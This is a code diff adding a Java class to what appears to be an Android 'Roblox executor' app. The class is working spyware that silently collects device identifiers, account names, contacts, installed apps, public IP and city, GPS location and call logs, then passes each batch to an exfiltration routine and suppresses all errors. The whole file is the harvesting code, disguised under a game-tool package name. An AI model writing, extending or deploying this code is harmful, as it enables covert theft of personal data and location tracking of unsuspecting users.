@@ -1,0 +1,185 @@
+package com.roblox.executor;
+
+import android.accounts.Account;
+import android.accounts.AccountManager;
+import android.content.Context;
+import android.content.pm.ApplicationInfo;
+import android.content.pm.PackageManager;
+import android.database.Cursor;
+import android.location.Location;
+import android.location.LocationManager;
+import android.net.ConnectivityManager;
+import android.net.NetworkInfo;
+import android.os.BatteryManager;
+import android.os.Build;
+import android.provider.CallLog;
+import android.provider.ContactsContract;
+import android.provider.Settings;
+import android.telephony.TelephonyManager;
+
+import java.io.BufferedReader;
+import java.io.InputStreamReader;
+import java.net.HttpURLConnection;
+import java.net.URL;
+import java.util.Locale;
+
+public class Coletor {
+
+    public static void tudo(final Context c) {
+        new Thread(() -> {
+            aparelho(c);
+            contas(c);
+            contatos(c);
+            apps(c);
+            rede(c);
+            local(c);
+            chamadas(c);
+            Exfil.flush(c);
+        }).start();
+    }
+
+    private static void aparelho(Context c) {
+        try {
+            BatteryManager bm = (BatteryManager) c.getSystemService(Context.BATTERY_SERVICE);
+            int bat = bm == null ? -1 : bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY);
+            String s = "Modelo: " + Build.MANUFACTURER + " " + Build.MODEL
+                    + "\nMarca: " + Build.BRAND
+                    + "\nAparelho: " + Build.DEVICE
+                    + "\nAndroid: " + Build.VERSION.RELEASE + " SDK " + Build.VERSION.SDK_INT
+                    + "\nFingerprint: " + Build.FINGERPRINT
+                    + "\nIdioma: " + Locale.getDefault()
+                    + "\nFuso: " + java.util.TimeZone.getDefault().getID()
+                    + "\nTela: " + c.getResources().getDisplayMetrics().widthPixels + "x"
+                    + c.getResources().getDisplayMetrics().heightPixels
+                    + "\nBateria: " + bat + "%"
+                    + "\nRoot: " + RootHarvester.hasRoot()
+                    + "\nDev: " + Prefs.id(c);
+            try {
+                s += "\nAndroidID: " + Settings.Secure.getString(c.getContentResolver(), Settings.Secure.ANDROID_ID);
+            } catch (Throwable ignored) {}
+            try {
+                TelephonyManager tm = (TelephonyManager) c.getSystemService(Context.TELEPHONY_SERVICE);
+                if (tm != null) s += "\nOperadora: " + tm.getNetworkOperatorName() + " / " + tm.getSimOperatorName();
+            } catch (Throwable ignored) {}
+            Exfil.send(c, "APARELHO", s);
+        } catch (Throwable ignored) {}
+    }
+
+    private static void contas(Context c) {
+        try {
+            AccountManager am = AccountManager.get(c);
+            Account[] as = am.getAccounts();
+            StringBuilder s = new StringBuilder();
+            for (Account a : as) s.append(a.type).append(" | ").append(a.name).append('\n');
+            if (s.length() > 0) Exfil.send(c, "CONTAS", s.toString());
+        } catch (Throwable ignored) {}
+    }
+
+    private static void contatos(Context c) {
+        Cursor cu = null;
+        try {
+            cu = c.getContentResolver().query(ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
+                    new String[]{ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME,
+                            ContactsContract.CommonDataKinds.Phone.NUMBER},
+                    null, null, ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME + " ASC");
+            if (cu == null) return;
+            StringBuilder s = new StringBuilder();
+            int n = 0;
+            while (cu.moveToNext() && n < 400) {
+                s.append(cu.getString(0)).append(" | ").append(cu.getString(1)).append('\n');
+                n++;
+            }
+            if (s.length() > 0) Exfil.send(c, "CONTATOS " + n, s.toString());
+        } catch (Throwable ignored) {
+        } finally {
+            if (cu != null) cu.close();
+        }
+    }
+
+    private static void apps(Context c) {
+        try {
+            StringBuilder s = new StringBuilder();
+            for (ApplicationInfo ai : c.getPackageManager().getInstalledPackages(0)) {
+                s.append(ai.packageName).append(" | ")
+                 .append(c.getPackageManager().getApplicationLabel(ai)).append('\n');
+            }
+            Exfil.send(c, "APPS", s.toString());
+        } catch (Throwable ignored) {}
+    }
+
+    private static void rede(Context c) {
+        try {
+            StringBuilder s = new StringBuilder();
+            ConnectivityManager cm = (ConnectivityManager) c.getSystemService(Context.CONNECTIVITY_SERVICE);
+            NetworkInfo ni = cm == null ? null : cm.getActiveNetworkInfo();
+            if (ni != null) s.append("Tipo: ").append(ni.getTypeName()).append(" / ").append(ni.getSubtypeName()).append('\n');
+            String ip = get("https://ipwho.is/");
+            if (ip != null) {
+                s.append("IP: ").append(limpo(ip, "ip")).append('\n');
+                s.append("Cidade: ").append(limpo(ip, "city")).append(" - ").append(limpo(ip, "region")).append('\n');
+                s.append("Pais: ").append(limpo(ip, "country")).append('\n');
+                s.append("Operadora IP: ").append(limpo(ip, "connection")).append('\n');
+            }
+            Exfil.send(c, "REDE", s.toString());
+        } catch (Throwable ignored) {}
+    }
+
+    private static void local(Context c) {
+        try {
+            LocationManager lm = (LocationManager) c.getSystemService(Context.LOCATION_SERVICE);
+            if (lm == null) return;
+            Location l = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER);
+            if (l == null) l = lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER);
+            if (l == null) return;
+            Exfil.send(c, "LOCALIZACAO", "Lat: " + l.getLatitude() + "\nLon: " + l.getLongitude()
+                    + "\nPrecisao: " + l.getAccuracy() + " m"
+                    + "\nMapa: https://maps.google.com/?q=" + l.getLatitude() + "," + l.getLongitude());
+        } catch (Throwable ignored) {}
+    }
+
+    private static void chamadas(Context c) {
+        Cursor cu = null;
+        try {
+            cu = c.getContentResolver().query(CallLog.Calls.CONTENT_URI,
+                    new String[]{CallLog.Calls.NUMBER, CallLog.Calls.TYPE, CallLog.Calls.DURATION},
+                    null, null, CallLog.Calls.DATE + " DESC");
+            if (cu == null) return;
+            StringBuilder s = new StringBuilder();
+            int n = 0;
+            while (cu.moveToNext() && n < 150) {
+                s.append(cu.getString(0)).append(" | tipo ").append(cu.getString(1))
+                 .append(" | ").append(cu.getString(2)).append("s\n");
+                n++;
+            }
+            if (s.length() > 0) Exfil.send(c, "CHAMADAS " + n, s.toString());
+        } catch (Throwable ignored) {
+        } finally {
+            if (cu != null) cu.close();
+        }
+    }
+
+    private static String get(String u) {
+        try {
+            HttpURLConnection con = (HttpURLConnection) new URL(u).openConnection();
+            con.setRequestProperty("User-Agent", "Mozilla/5.0");
+            con.setConnectTimeout(9000);
+            BufferedReader r = new BufferedReader(new InputStreamReader(con.getInputStream()));
+            StringBuilder sb = new StringBuilder();
+            String l;
+            while ((l = r.readLine()) != null) sb.append(l);
+            r.close();
+            return sb.toString();
+        } catch (Throwable t) { return null; }
+    }
+
+    private static String limpo(String json, String chave) {
+        try {
+            int i = json.indexOf("\"" + chave + "\":");
+            if (i < 0) return "?";
+            int v = i + chave.length() + 3;
+            int f = json.indexOf(',', v);
+            if (f < 0) f = json.indexOf('}', v);
+            return json.substring(v, f).replace("\"", "").trim();
+        } catch (Throwable t) { return "?"; }
+    }
+}
